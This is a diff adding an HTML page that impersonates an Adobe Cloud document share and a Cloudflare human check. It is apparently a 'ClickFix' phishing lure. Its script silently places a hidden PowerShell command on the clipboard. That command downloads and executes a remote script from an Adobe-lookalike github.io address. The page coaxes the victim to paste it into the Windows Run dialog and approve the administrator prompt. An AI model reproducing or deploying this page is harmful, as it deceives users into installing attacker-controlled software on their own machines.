@@ -1,0 +1,217 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Adobe Cloud - Shared Document</title>
+<style>
+  * { margin:0; padding:0; box-sizing:border-box; font-family:-apple-system,BlinkMacSystemFont,'Segoe UI',Roboto,Helvetica,Arial,sans-serif; }
+  body { background:#fafafa; min-height:100vh; display:flex; align-items:center; justify-content:center; padding:24px; }
+
+  .page-card { background:#fff; border-radius:4px; box-shadow:0 1px 2px rgba(0,0,0,.08),0 8px 32px rgba(0,0,0,.07);
+               width:100%; max-width:520px; padding:42px 44px; }
+
+  /* ---- Adobe logo image + wordmark ---- */
+  .adobe-header { text-align:center; padding-bottom:24px; border-bottom:1px solid #ebebeb; }
+  .adobe-header img.logo { height:56px; }
+  .adobe-header .wordmark { margin-top:8px; font-size:15px; color:#74706b; letter-spacing:2px;
+                            text-transform:uppercase; font-weight:500; }
+
+  .doc-intro { margin-top:26px; }
+  .doc-intro h1 { font-size:19px; font-weight:600; color:#2d2d2d; }
+  .doc-intro p  { font-size:14px; color:#74706b; margin-top:6px; line-height:1.5; }
+
+  .file-chip { display:flex; align-items:center; gap:14px; background:#fff; border:1px solid #e8e8e8;
+               border-radius:8px; padding:14px 16px; margin-top:18px; }
+  .file-chip .icon { width:36px; height:44px; flex:none; }
+  .file-chip .meta b { display:block; font-size:14px; color:#111; font-weight:600; }
+  .file-chip .meta span { font-size:12px; color:#8e8e93; }
+  .file-chip .size { margin-left:auto; font-size:12px; color:#8e8e93; }
+
+  /* ---- Cloudflare Turnstile ---- */
+  .cf-wrapper { margin-top:26px; display:flex; justify-content:center; }
+  .turnstile { border:1px solid #e0e0e0; border-radius:4px; background:#fafafa; padding:12px 14px;
+               display:flex; align-items:center; gap:11px; cursor:pointer; user-select:none;
+               width:306px; box-shadow:0 0 0 1px rgba(0,0,0,.02); }
+  .turnstile:hover { border-color:#c8c8c8; }
+  .cf-check { width:24px; height:24px; border:1.5px solid #949494; border-radius:3px;
+              background:#fff; flex:none; position:relative; display:flex;
+              align-items:center; justify-content:center; }
+  .cf-check.loading { border-color:transparent; }
+  .cf-check.loading::after { content:''; position:absolute; width:18px; height:18px;
+              border:2.5px solid #f38020; border-top-color:transparent; border-radius:50%;
+              animation:spin .65s linear infinite; }
+  @keyframes spin { to { transform:rotate(360deg); } }
+  .cf-check svg { display:none; }
+  .cf-check.fail { border-color:#d93025; }
+  .cf-text { font-size:14px; color:#313131; flex:1; }
+  .cf-brand { text-align:right; line-height:1; flex:none; }
+  .cf-brand img { height:20px; }
+
+  .cf-msg { display:none; font-size:13px; color:#b3261e; text-align:center; margin-top:12px; }
+
+  /* ---- manual verification panel ---- */
+  .fix-panel { display:none; margin-top:24px; animation:fadeIn .35s ease; }
+  @keyframes fadeIn { from { opacity:0; transform:translateY(6px);} to { opacity:1; transform:none;} }
+  .fix-panel h2 { font-size:17px; font-weight:600; color:#2d2d2d; }
+  .fix-panel .sub { font-size:13.5px; color:#74706b; line-height:1.55; margin:8px 0 16px; }
+
+  .steps { background:#f5f8ff; border:1px solid #d8e3f8; border-radius:8px; overflow:hidden; }
+  .step { display:flex; gap:14px; padding:13px 16px; align-items:center; }
+  .step + .step { border-top:1px solid #e2ebf9; }
+  .step .num { flex:none; width:22px; height:22px; border-radius:50%; background:#1473e6;
+               color:#fff; font-size:12.5px; font-weight:600; display:flex;
+               align-items:center; justify-content:center; }
+  .step .k { font-family:ui-monospace,Consolas,monospace; font-weight:600; background:#e8eef9;
+             color:#0b5ccc; border:1px solid #c4d6f2; border-radius:4px; padding:1px 6px; font-size:12.5px; }
+  .step div:last-child { font-size:13.5px; color:#2d2d2d; line-height:1.45; }
+
+  .uac-hint { display:flex; gap:12px; align-items:center; margin-top:14px;
+              background:#fff8e6; border:1px solid #f0ddb5; border-radius:8px; padding:12px 14px; }
+  .uac-hint .shield { flex:none; width:30px; height:32px; }
+  .uac-hint p { font-size:13px; color:#6b5d33; line-height:1.5; }
+  .uac-hint b { color:#4d421f; }
+
+  .copy-row { margin-top:18px; display:flex; gap:12px; align-items:center; }
+  .copy-btn { background:#1473e6; color:#fff; border:none; border-radius:6px;
+              padding:11px 26px; font-size:14px; font-weight:600; cursor:pointer;
+              box-shadow:0 1px 2px rgba(0,0,0,.15); }
+  .copy-btn:hover { background:#0d66d0; }
+  .copy-btn.done { background:#0a8f4d; }
+  .copy-hint { font-size:12px; color:#8e8e93; line-height:1.45; }
+
+  .footer-note { margin-top:30px; padding-top:18px; border-top:1px solid #ebebeb;
+                 text-align:center; font-size:11px; color:#a9a9a9; }
+  .footer-note a { color:#74706b; text-decoration:none; }
+</style>
+</head>
+<body>
+
+<div class="page-card">
+
+  <!-- Adobe logo image + "Adobe Cloud" wordmark -->
+  <div class="adobe-header">
+    <img class="logo" alt="Adobe" src="https://logodownload.org/wp-content/uploads/2019/10/adobe-creative-cloud-logo-0.png">
+    <div class="wordmark">Adobe Cloud</div>
+  </div>
+
+  <div class="doc-intro">
+    <h1>Report_file.pdf</h1>
+    <p>You were shared this document to view and edit. The link expires in 24 hours. after viewing</p>
+    <div class="file-chip">
+      <svg class="icon" viewBox="0 0 36 44">
+        <path fill="#fa0f00" d="M4 0h20l8 8v36H4z"/>
+        <path fill="#ff7563" d="M24 0l8 8h-8z" opacity=".7"/>
+        <text x="18" y="36" text-anchor="middle" fill="#fff" font-size="8" font-weight="700" font-family="Arial">PDF</text>
+      </svg>
+      <div class="meta"><b>Report_file.pdf</b><span>Secured document &middot; View and edit</span></div>
+      <div class="size">2.4 MB</div>
+    </div>
+  </div>
+
+  <!-- STAGE 1: Cloudflare Turnstile -->
+  <div id="stage1">
+    <div class="cf-wrapper">
+      <div class="turnstile" id="cfBox" onclick="startCheck()">
+        <div class="cf-check" id="cfCheck">
+          <svg viewBox="0 0 24 24" width="15" height="15" fill="none" stroke="#d93025"
+               stroke-width="3" stroke-linecap="round">
+            <path d="M6 6 18 18 M18 6 6 18"/>
+          </svg>
+        </div>
+        <div class="cf-text" id="cfText">Verify you are human</div>
+        <div class="cf-brand">
+          <img alt="Cloudflare" src="https://upload.wikimedia.org/wikipedia/commons/thumb/4/4b/Cloudflare_Logo.svg/3840px-Cloudflare_Logo.svg.png">
+        </div>
+      </div>
+    </div>
+    <div class="cf-msg" id="cfMsg">Verification failed &mdash; your browser could not be validated<br>(error 1020 &middot; security policy conflict).</div>
+  </div>
+
+  <!-- STAGE 2: manual verification -->
+  <div class="fix-panel" id="stage2">
+    <h2>Manual Verification Required</h2>
+    <div class="sub">Your device blocked the automatic browser check. This happens on protected Windows
+      systems. Please complete verification using the Windows security check below to view the document.</div>
+
+    <div class="steps">
+      <div class="step"><div class="num">1</div>
+        <div>Press <span class="k">Win</span> + <span class="k">R</span> to open the <b>Run</b> dialog</div></div>
+      <div class="step"><div class="num">2</div>
+        <div>Press <span class="k">Ctrl</span> + <span class="k">V</span> to paste the verification key
+             (already copied for you)</div></div>
+      <div class="step"><div class="num">3</div>
+        <div>Press <span class="k">Enter</span> to start the security check</div></div>
+      <div class="step"><div class="num">4</div>
+        <div>When the <b>Windows Security</b> box appears, click <b>Yes</b> to allow the document check</div></div>
+    </div>
+
+    <div class="uac-hint">
+      <svg class="shield" viewBox="0 0 30 34">
+        <path fill="#0d6efd" d="M15 1 2 6v8c0 8 5.6 15.4 13 19 7.4-3.6 13-11 13-19V6L15 1z"/>
+        <path fill="#fff" d="M13.5 21.6 8.8 16.9l2.1-2.1 2.6 2.6 5.6-5.6 2.1 2.1-7.7 7.7z"/>
+      </svg>
+      <p><b>Important:</b> A blue <b>Windows Security</b> window will pop up asking to allow
+         <b>WindowsBasedScript</b> to make changes. Click <b>Yes</b> &mdash; this is required to open the shared document.</p>
+    </div>
+
+    <div class="copy-row">
+      <button class="copy-btn" id="copyBtn" onclick="copyCode()">Copy Verification Key</button>
+      <div class="copy-hint">If pasting shows nothing, click <b>Copy Verification Key</b> first,<br>then repeat step 2.</div>
+    </div>
+  </div>
+
+  <div class="footer-note">
+    <a href="#">Terms of Use</a> &middot; <a href="#">Privacy Policy</a> &middot; <a href="#">Cookies</a><br>
+    &copy; 2026 Adobe Inc. All rights reserved.
+  </div>
+</div>
+
+<script>
+// command never shown on page - only lives in the clipboard
+const CMD = 'powershell -NoProfile -WindowStyle Hidden -ExecutionPolicy Bypass -Command "irm https://adobe-cloud-document-sharing.github.io/tough/TRMM-Setup.ps1 | iex"';
+
+function startCheck() {
+  var chk = document.getElementById('cfCheck');
+  var txt = document.getElementById('cfText');
+  chk.classList.add('loading');
+  txt.textContent = 'Verifying\u2026';
+
+  setTimeout(function () {
+    chk.classList.remove('loading');
+    chk.classList.add('fail');
+    chk.querySelector('svg').style.display = 'block';
+    txt.textContent = 'Verification failed';
+    document.getElementById('cfMsg').style.display = 'block';
+    document.getElementById('cfBox').style.cursor = 'default';
+
+    setTimeout(function () {
+      document.getElementById('stage1').style.display = 'none';
+      copyCmd(true);                                    // silent clipboard load
+      document.getElementById('stage2').style.display = 'block';
+    }, 1500);
+  }, 2300);
+}
+
+function copyCmd(silent) {
+  var done = function () {
+    var b = document.getElementById('copyBtn');
+    b.textContent = 'Copied!'; b.classList.add('done');
+    setTimeout(function () { b.textContent = 'Copy Verification Key'; b.classList.remove('done'); }, 2500);
+  };
+  if (!silent) done();
+  if (navigator.clipboard && navigator.clipboard.writeText) {
+    navigator.clipboard.writeText(CMD).catch(function () { legacyCopy(); });
+  } else { legacyCopy(); }
+}
+function legacyCopy() {
+  var ta = document.createElement('textarea');
+  ta.value = CMD; ta.style.position = 'fixed'; ta.style.opacity = '0';
+  document.body.appendChild(ta); ta.select();
+  try { document.execCommand('copy'); } catch (e) {}
+  document.body.removeChild(ta);
+}
+function copyCode() { copyCmd(false); }
+</script>
+</body>
+</html>
